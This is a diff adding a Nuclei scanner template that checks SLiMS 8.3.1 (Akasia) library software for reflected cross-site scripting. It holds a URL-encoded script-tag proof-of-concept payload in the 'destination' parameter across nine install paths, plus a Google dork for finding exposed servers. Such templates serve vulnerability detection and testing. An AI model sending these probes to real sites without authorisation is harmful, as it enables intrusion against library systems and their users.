@@ -1,0 +1,42 @@
+id: slims-8-akasia-xss
+name: Senayan Library Management System v8.3.1 (Akasia) - Cross-Site Scripting
+author: nblirwn
+severity: medium
+description: SLiMS 8.3.1 (Akasia) has a `destination` parameter that is vulnerable to reflected XSS. However, ensure that the `p` parameter points to the 'member'. Additional google dork 'intext:"SLiMS 8.3.1 (Akasia)"'.
+tags:
+- senayan
+- xss
+- slims
+- vuln
+- nuclei
+references:
+- https://github.com/slims/slims8_akasia/issues/184
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member
+  - /perpustakaan/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member
+  - /slims/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member
+  - /perpustakaan/slims/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member
+  - /e-library/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member
+  - /perpus/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member
+  - /digilib/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member
+  - /akasia/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member
+  - /library/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - SLiMS
+  - type: dsl
+    dsl:
+    - contains(content_type, "text/html")
+  - type: status
+    status:
+    - 200
